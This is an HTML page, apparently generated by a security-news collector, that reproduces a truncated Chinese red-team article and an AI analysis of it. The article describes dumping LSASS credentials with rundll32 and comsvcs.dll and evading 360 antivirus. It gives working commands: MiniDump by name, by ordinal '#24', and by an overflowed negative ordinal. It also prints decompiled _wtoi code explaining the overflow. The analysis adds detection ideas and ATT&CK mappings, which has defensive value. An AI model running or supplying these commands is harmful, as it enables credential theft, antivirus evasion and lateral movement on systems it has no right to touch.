@@ -1,0 +1,322 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Rundll32再获新生：Dump Lsass免杀绕过最新版360杀软 - 安全知识库</title>
+    <style>
+        :root {
+            --primary: #2196f3;
+            --primary-dark: #1976d2;
+            --accent: #00bcd4;
+            --bg: #f5f7fa;
+            --card-bg: #ffffff;
+            --text: #333;
+            --text-light: #666;
+            --border: #e0e0e0;
+            --tag-bg: #e3f2fd;
+            --tag-text: #1565c0;
+            --danger: #f44336;
+        }
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, "Helvetica Neue", Arial, "PingFang SC", "Microsoft YaHei", sans-serif;
+            background: var(--bg);
+            color: var(--text);
+            line-height: 1.6;
+        }
+        /* 顶部横幅 */
+        .hero {
+            background: linear-gradient(135deg, var(--primary), var(--accent));
+            color: #fff;
+            padding: 60px 20px 40px;
+            text-align: center;
+            box-shadow: 0 4px 20px rgba(0,0,0,.15);
+        }
+        .hero h1 { font-size: 2.4em; margin-bottom: 10px; }
+        .hero p { font-size: 1.1em; opacity: .9; }
+        .hero .stats { margin-top: 20px; display: flex; justify-content: center; gap: 30px; flex-wrap: wrap; }
+        .hero .stat { text-align: center; }
+        .hero .stat .num { font-size: 2em; font-weight: 700; }
+        .hero .stat .label { font-size: .85em; opacity: .85; }
+        /* 导航/筛选 */
+        .toolbar {
+            background: var(--card-bg);
+            padding: 15px 20px;
+            border-bottom: 1px solid var(--border);
+            position: sticky; top: 0; z-index: 100;
+            box-shadow: 0 2px 8px rgba(0,0,0,.06);
+        }
+        .toolbar-inner {
+            max-width: 1200px; margin: 0 auto;
+            display: flex; gap: 12px; align-items: center; flex-wrap: wrap;
+        }
+        .toolbar input[type="text"] {
+            flex: 1; min-width: 200px;
+            padding: 8px 14px; border: 1px solid var(--border);
+            border-radius: 20px; font-size: .95em; outline: none;
+        }
+        .toolbar input[type="text"]:focus { border-color: var(--primary); }
+        .toolbar select {
+            padding: 8px 12px; border: 1px solid var(--border);
+            border-radius: 20px; background: #fff; cursor: pointer; font-size: .9em;
+        }
+        /* 标签云 */
+        .tag-cloud {
+            max-width: 1200px; margin: 20px auto; padding: 0 20px;
+            display: flex; gap: 10px; flex-wrap: wrap; justify-content: center;
+        }
+        .tag-cloud a {
+            padding: 5px 14px; background: var(--tag-bg); color: var(--tag-text);
+            border-radius: 15px; text-decoration: none; font-size: .85em;
+            transition: .2s;
+        }
+        .tag-cloud a:hover { background: var(--primary); color: #fff; }
+        .tag-cloud a .count { opacity: .6; font-size: .85em; }
+        /* 文章列表 */
+        .container { max-width: 1200px; margin: 0 auto; padding: 20px; }
+        .article-grid {
+            display: grid; grid-template-columns: repeat(auto-fill, minmax(340px, 1fr));
+            gap: 20px;
+        }
+        .card {
+            background: var(--card-bg); border-radius: 12px; overflow: hidden;
+            box-shadow: 0 2px 12px rgba(0,0,0,.08); transition: .25s;
+            display: flex; flex-direction: column;
+        }
+        .card:hover { transform: translateY(-4px); box-shadow: 0 8px 24px rgba(0,0,0,.12); }
+        .card-banner { width: 100%; height: 170px; object-fit: cover; background: linear-gradient(135deg,#eceff1,#cfd8dc); }
+        .card-body { padding: 16px 18px; flex: 1; display: flex; flex-direction: column; }
+        .card-meta { font-size: .8em; color: var(--text-light); margin-bottom: 8px; }
+        .card-meta .site-badge {
+            display: inline-block; padding: 2px 8px; border-radius: 10px;
+            background: var(--tag-bg); color: var(--tag-text); margin-right: 8px; font-weight: 600;
+        }
+        .card-title { font-size: 1.05em; font-weight: 600; margin-bottom: 8px; line-height: 1.4; }
+        .card-title a { color: var(--text); text-decoration: none; }
+        .card-title a:hover { color: var(--primary); }
+        .card-summary { font-size: .88em; color: var(--text-light); flex: 1; }
+        .card-tags { margin-top: 10px; display: flex; gap: 6px; flex-wrap: wrap; }
+        .card-tag {
+            padding: 2px 10px; border-radius: 12px; font-size: .75em;
+            background: var(--tag-bg); color: var(--tag-text);
+        }
+        .card-tag.unmatched { background: #fff3e0; color: #e65100; }
+        .card-footer { margin-top: 12px; display: flex; justify-content: space-between; align-items: center; }
+        .card-footer a.read { color: var(--primary); text-decoration: none; font-size: .85em; font-weight: 600; }
+        .card-footer a.read:hover { text-decoration: underline; }
+        /* 单文章详情 */
+        .detail { max-width: 860px; margin: 0 auto; padding: 30px 20px 60px; }
+        .detail h1 { margin-bottom: 12px; line-height: 1.3; }
+        .detail .meta { color: var(--text-light); margin-bottom: 24px; font-size: .9em; }
+        .detail .analysis {
+            background: var(--card-bg); border-radius: 12px; padding: 24px 28px;
+            box-shadow: 0 2px 12px rgba(0,0,0,.06); white-space: pre-wrap;
+            line-height: 1.8; font-size: .95em;
+        }
+        .detail .section-title { margin: 20px 0 10px; font-size: 1.1em; color: var(--primary-dark); }
+        .back-link { color: var(--primary); text-decoration: none; margin-bottom: 20px; display: inline-block; }
+        .back-link:hover { text-decoration: underline; }
+        .empty { text-align: center; padding: 60px 20px; color: var(--text-light); }
+        footer { text-align: center; padding: 30px; color: var(--text-light); font-size: .85em; }
+        @media (max-width: 600px) {
+            .hero h1 { font-size: 1.6em; }
+            .article-grid { grid-template-columns: 1fr; }
+        }
+    </style>
+</head>
+<body>
+    <div class="hero">
+        <h1>📡 安全知识库</h1>
+        <p>技术博客文章 AI 分析与可视化收集</p>
+    </div>
+<div class="detail">
+    <a class="back-link" href="../index.html">← 返回列表</a>
+    <h1>Rundll32再获新生：Dump Lsass免杀绕过最新版360杀软</h1>
+    <p style="color:#999;font-size:.9em;font-style:italic;margin-bottom:16px;">原标题：Rundll32又活了 Dump Lsass免杀过最新360</p>
+    <div class="meta">
+        <span class="site-badge" style="display:inline-block;padding:2px 8px;border-radius:10px;background:#e3f2fd;color:#1565c0;font-weight:600;">xz</span>
+        发布日期：2026-06-10
+ · 作者：Ting · <a href="https://xz.aliyun.com/news/92289" target="_blank" rel="noopener" style="color:#2196f3;">查看原文 ↗</a>    </div>
+
+    <div style="margin-bottom:16px;">
+        <strong>原始标签：</strong>
+        <span style="padding:2px 8px;background:#f5f5f5;border-radius:8px;font-size:.8em;margin:2px;">二进制安全</span>
+    </div>
+
+    <div style="margin-bottom:20px;">
+        <strong>AI 匹配标签：</strong>
+        <div class="tag-group" style="margin-top:8px;">
+            <span class="card-tag" style="display:inline-block;padding:4px 12px;border-radius:12px;font-size:.9em;background:#e3f2fd;color:#1565c0;">主机安全</span>：LotL攻击、防御规避、横向移动        </div>
+    </div>
+
+    <h2 class="section-title">📋 AI 分析报告</h2>
+    <div class="analysis">攻击事件背景：
+该文章属于红队攻防技术分享，聚焦于Windows环境下转储LSASS（本地安全授权子系统服务）进程内存以提取凭据哈希的关键攻击环节。LSASS内存中缓存着NTLM哈希、明文密码等敏感凭据，攻击者获取后可通过Pass-the-Hash等手法实现横向移动。文章指出传统dump工具（procdump、sqldumper、createdump、avdump、rdleakdiag、mimikatz等）已被主流杀软特征识别，因此分享一种利用rundll32导出序号解析机制与_wtoi整数溢出的新型免杀技术。
+
+时间线：
+- 文章发布于2026-06-10，属于当前仍可用的活跃攻击技术；
+- 早期阶段：procdump、mimikatz等直接dump方式已普遍被杀软查杀；
+- 基础版：rundll32 comsvcs.dll MiniDump方式因&#34;MiniDump&#34;导出函数名字符串特征被杀软重点监控；
+- 进阶版一：利用rundll32对#前缀参数的导出序号解析机制，以&#39;#24&#39;（MiniDump的导出序号）替代函数名，火绒不拦截但360仍拦截；
+- 进阶版二：利用msvcrt.dll中_wtoi实现的32位整数溢出，构造超长负数字符串绕过基于数字特征的检测规则，成功绕过最新360。
+
+攻击原理：
+1. LotL就地取材：rundll32是Windows合法签名二进制，comsvcs.dll是系统自带COM服务组件库，其MiniDump导出函数可对任意进程执行内存转储，全程无需落地任何自定义恶意文件，属于典型的Living off the Land攻击；
+2. 序号解析规避：rundll32命令行第二个参数若以#开头，则不按函数名解析而按导出序号解析，通过IDA逆向确认MiniDump在comsvcs.dll中的导出序号为24；
+3. 整数溢出绕过：逆向链条为rundll32的_FindCommandFunction → msvcrt.dll导出的_wtoi → 底层实现wcstoxlX。wcstoxlX在循环计算v11 = v11*10 + digit时使用32位无符号运算自动模2^32，构造超长负数&#34;-999...9976&#34;（34位数字）溢出计算后v11=24，走负数分支返回-24（0xFFFFFFE8），上层代码对序号取负后得到24，成功通过GetProcAddress匹配MiniDump导出序号；
+4. 特征泛化：由于模2^32同余的数字有无穷多个，即使某个具体数字被加入杀软规则，仍可批量生成大量等效数字持续绕过，使基于静态特征的检测难以覆盖。
+
+攻击详情：
+- 溢出数学过程：输入负号+超长数字，每步v11 = v11*10 + digit并模2^32=4294967296，最终v11=24；负数分支result=-v11=-24；_wtoi将64位-24截断为32位返回0xFFFFFFE8；rundll32上层对序号取负得24，解析到MiniDump；
+- 武器化脚本：文章提供Python脚本，基于模2^32同余原理（val = base_int + k*mod）批量生成约40个等效超长数字，并设置最小位数约束确保数字足够长以规避规则匹配；
+- 实测效果：火绒对序号版（&#39;#24&#39;）不拦截；360对序号版拦截但对溢出版超长负数不拦截。
+
+攻击特征：
+- 命令行特征：rundll32调用&#34;C:\windows\system32\comsvcs.dll,#-999...9976&#34;形式，第二参数为#开头+超长负数字符串（20位以上数字）；
+- 进程行为：rundll32.exe进程对lsass.exe执行MiniDump内存转储，伴随对lsass进程句柄打开与内存读取操作；
+- 落地文件：生成dump.bin/lsass_dump.bin等转储文件，包含LSASS进程内存中的凭据信息；
+- MITRE ATT&amp;CK映射：T1003.001（LSASS内存凭据转储）、T1218.011（Rundll32系统二进制代理执行）、T1562（防御规避）、T1021（横向移动前置）；
+- 检测建议（防御视角）：可监控rundll32命令行中#后跟超长数字的异常模式、rundll32加载comsvcs.dll并访问lsass进程的行为，以及对lsass.exe的异常句柄操作与内存读取行为。</div>
+    <p style="margin-top:10px;color:#999;font-size:.8em;">分析时间：2026-12-19T21:09:00</p>
+
+    <h2 class="section-title">📄 文章正文</h2>
+    <p style="margin-bottom:10px;color:#666;font-size:.9em;"><strong>英文原标题：</strong>Rundll32又活了 Dump Lsass免杀过最新360</p>
+    <div class="analysis" style="white-space:pre-wrap;">最近攻防的项目也逐渐多起来了，红队中少不了要去dump一下lsass，去获取一些hash，进一步横向。
+这里分享一种目前仍然适用的“dump lsass 免杀过最新360”方法。
+​
+过去dump lsass的方法很多，例如
+procdump、sqldumper、
+createdump、avdum
+p、rdleakdiag、rundll32等，或者直接使用
+mimikatz。
+但很多已经不免杀了
+而wtoi溢出让rundll32活了
+目前我们知道这种写法是可以dump lsass成功的，但是不免杀
+rundll32 comsvcs.dll MiniDump  %LSASS_PID% dump.bin full
+以上有一个很明显的特征“MiniDump”这个导出函数的dump lsass的关键，所以备受杀软关注
+而rundll32如果第二个参数首字符是 #，则不会当成函数名，而是解析为导出序号 ordinal
+我们用IDA来看看MiniDump的导出序号是什么 是24
+因此有了下面的命令
+rundll32 comsvcs.dll &#39;#24&#39; %LSASS_PID% dump.bin full
+目前火绒是没有拦截的，不过360是有拦截的
+那么就引出了下面的进阶版 下面来讲解原理
+rundll32 &#34;C:\windows\system32\comsvcs.dll,#-9999999999999999999999999999999976&#34;  %LSASS_PID% C:\lsass_dump.bin full
+通过逆向发现 _FindCommandFunction函数处理了#后面的数字 用的是wtoi
+而这个_wtoi是一个导出函数 本身rundll32自定义的
+查看exports表 可以发现是用的msvcrt.dll导出的_wtoi
+那么继续分析msvcrt.dll中的_wtoi
+真正实现_wtoi 的函数是这个wcstoxlX
+__int64 __fastcall wcstoxlX(struct localeinfo_struct *a1, wint_t *a2, wint_t **a3, unsigned int a4, int a5, int a6)
+{
+  wint_t *v9; // rbx
+  wint_t v10; // bp
+  unsigned int v11; // edi
+  int v12; // esi
+  unsigned int v13; // r13d
+  unsigned int v14; // ecx
+  int v15; // ecx
+  wint_t *v16; // rbx
+  __int64 result; // rax
+  __crt_locale_pointers Locale; // [rsp+30h] [rbp-48h] BYREF
+  __int64 v19; // [rsp+40h] [rbp-38h]
+  char v20; // [rsp+48h] [rbp-30h]
+
+  _LocaleUpdate::_LocaleUpdate((_LocaleUpdate *)&amp;Locale, a1);
+  if ( a3 )
+    *a3 = a2;
+  if ( !a2 || a4 &amp;&amp; a4 - 2 &gt; 0x22 )
+  {
+    *errno() = 22;
+    invalid_parameter(nullptr, nullptr, nullptr, 0, 0);
+  }
+  v9 = a2 + 1;
+  *errno() = 0;
+  v10 = *a2;
+  v11 = 0;
+  while ( iswctype_l(v10, 8u, &amp;Locale) )
+    v10 = *v9++;
+  v12 = a5;
+  if ( v10 == &#39;-&#39; )
+  {
+    v12 = a5 | 2;
+  }
+  else if ( v10 != &#39;+&#39; )
+  {
+    goto LABEL_14;
+  }
+  v10 = *v9++;
+LABEL_14:
+  if ( a4 )
+  {
+    if ( a4 != 16 )
+      goto LABEL_24;
+    goto LABEL_21;
+  }
+  if ( !(unsigned int)wchartodigit(v10) )
+  {
+    if ( ((*v9 - 88) &amp; 0xFFDF) != 0 )
+    {
+      a4 = 8;
+      goto LABEL_24;
+    }
+    a4 = 16;
+LABEL_21:
+    if ( !(unsigned int)wchartodigit(v10) &amp;&amp; ((*v9 - 88) &amp; 0xFFDF) == 0 )
+    {
+      v10 = v9[1];
+      v9 += 2;
+    }
+    goto LABEL_24;
+  }
+  a4 = 10;
+LABEL_24:
+  v13 = 0xFFFFFFFF / a4;
+  while ( 1 )
+  {
+    v14 = wchartodigit(v10);
+    if ( v14 != -1 )
+      goto LABEL_31;
+    if ( (unsigned __int16)(v10 - 65) &gt; 0x19u &amp;&amp; (unsigned __int16)(v10 - 97) &gt; 0x19u )
+      break;
+    v15 = v10 - 32;
+    if ( (unsigned __int16)(v10 - 97) &gt; 0x19u )
+      v15 = v10;
+    v14 = v15 - 55;
+LABEL_31:
+    if ( v14 &gt;= a4 )
+      break;
+    v12 |= 8u;
+    if ( a6 || v11 &lt; v13 || v11 == v13 &amp;&amp; v14 &lt;= 0xFFFFFFFF % a4 )
+    {
+      v11 = v14 + a4 * v11;
+    }
+    else
+    {
+      v12 |= 4u;
+      if ( !a3 )
+        break;
+    }
+    v10 = *v9++;
+  }
+  v16 = v9 - 1;
+  if ( (v12 &amp; 8) != 0 )
+  {
+    if ( (v12 &amp; 4) == 0 )
+    {
+      if ( (v12 &amp; 1) != 0 )
+        goto LABEL_53;
+      if ( (v12 &amp; 2) != 0 )
+      {
+        if ( v11 &lt;= 0x80000000 )
+          goto LABEL_53;
+      }
+      else if ( v11 &lt;= 0x7FFFFFFF )
+      {
+        goto
+...(正文已截断，完整内容请查看原文)</div>
+</div>
+    <footer>
+        由知识收集程序自动生成 · 数据来源：xz    </footer>
+</body>
+</html>
